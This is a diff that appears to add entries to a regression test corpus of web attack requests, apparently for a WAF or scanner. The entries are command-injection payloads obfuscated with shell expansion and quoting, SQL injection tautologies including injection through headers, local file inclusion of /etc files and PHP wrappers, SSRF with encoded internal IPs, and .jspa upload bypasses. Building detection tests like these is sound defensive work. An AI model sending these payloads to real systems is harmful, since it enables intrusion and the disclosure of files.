@@ -6642,3 +6642,73 @@ GET /download?file=%ef%bc%8e%ef%bc%8e%2fetc%2fhostname
 GET /fetch?address=file:%ef%bc%8f%ef%bc%8f%ef%bc%8fetc%ef%bc%8fhostname
 GET /fetch?address=file:%c1%9c%c1%9cetc%c1%9chostname
 GET /fetch?url[]=file:readme
+
+# --- Strix deep DVWA regressions: POSIX empty expansion ($@, $*), quote
+#     concatenation ('', ""), and backslash command obfuscation. ---
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%0A%24%40id&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%0A%24*whoami&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%0A%241id&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%0A%24!hostname&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%3B%24%7B%40%7Dhostname&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%3Bi%24%40d&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%3B%27%27hostname&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%3B%22%22id&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%3Bh%27%27ostname&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%3Bc%27a%27t%20%2Fetc%2Fhostname&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%3B%5Chostname&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%3Bw%5Choami&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%3Bu%5Cname&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%3B%5Ch%5Co%5Cs%5Ct%5Cn%5Ca%5Cm%5Ce&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%24%28%0Ahostname%29&Submit=Submit"
+
+# --- Strix deep DVWA & posture SQLi regressions: quote-adjacent OR/AND,
+#     keyword-free arithmetic predicates, || tautologies, HAVING/ORDER BY,
+#     and SQLi in headers. ---
+GET /vulnerabilities/sqli/?id=%27OR%271%27%3D%271&Submit=Submit
+GET /vulnerabilities/sqli/?id=-1%27or%271%27%3D%271&Submit=Submit
+GET /vulnerabilities/sqli/?id=%22OR%221%22%3D%221&Submit=Submit
+GET /vulnerabilities/sqli/?id=%27%20OR%271%27%3D%271&Submit=Submit
+GET /vulnerabilities/sqli/?id=%27XOR%270%27%3D%271&Submit=Submit
+GET /vulnerabilities/sqli/?id=1%27%20AND%20CASE%20WHEN%201%3D1%20THEN%201%20ELSE%200%20END--&Submit=Submit
+GET /vulnerabilities/sqli/?id=1%27*%281%3D1%29%2B%270&Submit=Submit
+GET /vulnerabilities/sqli/?id=1%27*%28password%3E%275e%27%29%2B%270&Submit=Submit
+GET /vulnerabilities/sqli_blind/?id=1%27%2B%28user_id%3D1%29%2B%270&Submit=Submit
+GET /vulnerabilities/sqli_blind/?id=1%27*%281%29%2B%270&Submit=Submit
+POST /login header="Content-Type: application/x-www-form-urlencoded" body="username=alice%27%7C%7C%271%27%3D%271&password=wrong"
+GET /search?q=1%7C%7C1%3D1--
+GET /search?q=1%27%20HAVING%201%3D1--
+GET /search?q=1%27%20ORDER%20BY%201--
+GET /search?q=hello header="Referer: ' OR 1=1--"
+GET /search?q=hello header="X-Forwarded-For: 1' UNION SELECT 1,2--"
+
+# --- Strix deep DVWA LFI regressions: absolute OS paths in file/include
+#     parameters and additional PHP stream wrappers. ---
+GET /vulnerabilities/fi/?page=/etc/hostname
+GET /vulnerabilities/fi/?page=/etc/./hostname
+GET /vulnerabilities/fi/?page=%2Fetc%2Fhostname
+GET /vulnerabilities/fi/?page=/etc/os-release
+GET /vulnerabilities/fi/?page=/var/log/apache2/access.log
+GET /vulnerabilities/fi/?page=php://stdin
+GET /vulnerabilities/fi/?page=php://memory
+GET /vulnerabilities/fi/?page=compress.zlib:///etc/hostname
+GET /vulnerabilities/fi/?page=compress.bzip2:///tmp/config.ini
+
+# --- Strix posture SSRF regressions: dotted octal/hex IPv4, fullwidth and
+#     ideographic dot IPv4, and spaces after scheme slashes. ---
+GET /fetch?url=http%3A%2F%2F0254.021.0.1%3A8080%2Fhealth
+GET /fetch?url=http%3A%2F%2F172.021.0.1%3A8080%2Fhealth
+GET /fetch?url=http%3A%2F%2F0xac.0x11.0x0.0x1%3A8080%2Fhealth
+GET /fetch?url=http%3A%2F%2F0Xac.0X11.0x00.0x01%3A8080%2Fhealth
+GET /fetch?url=http%3A%2F%2Fuser%400254.021.0.1%3A8080%2Fhealth
+GET /fetch?url=http%3A%2F%2F172%E3%80%8217%E3%80%820%E3%80%821%3A8080%2Fhealth
+GET /fetch?url=http%3A%2F%2F172%EF%BC%8E17%EF%BC%8E0%EF%BC%8E1%3A8080%2Fhealth
+GET /fetch?url=http%3A%2F%2F127%EF%BD%A10%EF%BD%A10%EF%BD%A11%2F
+GET /fetch?url=http%3A%2F%2F%20172.17.0.1%3A8080%2Fhealth
+GET /fetch?url=http%3A%2F%2F%20127.0.0.1%3A8080%2Fhealth
+
+# --- Strix posture upload regressions: Struts/WebWork .jspa servlet action
+#     extension across multipart, query, JSON, and uploaded-path access. ---
+POST /upload header="Content-Type: multipart/form-data; boundary=X" body_file=payloads/upload-jspa.txt
+POST /upload?filename=action.jspa
+POST /api/upload header="Content-Type: application/json" body="{\"filename\":\"action.jspa\"}"
+GET /uploads/action.jspa
